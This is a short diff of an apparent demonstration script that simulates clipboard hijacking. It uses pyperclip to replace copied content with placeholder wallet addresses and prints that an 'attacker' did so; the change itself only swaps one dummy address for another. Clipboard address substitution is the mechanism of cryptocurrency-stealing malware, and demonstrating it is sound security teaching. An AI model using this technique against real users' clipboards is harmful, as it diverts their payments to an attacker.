@@ -11,5 +11,5 @@ pyperclip.copy(malicious)
 print("Attacker replaced clipboard with:", malicious)
 # attacker can replace again
 time.sleep(2)
-pyperclip.copy("0xBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBB")
+pyperclip.copy("0xAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA")
 print("Attacker replaced again.")
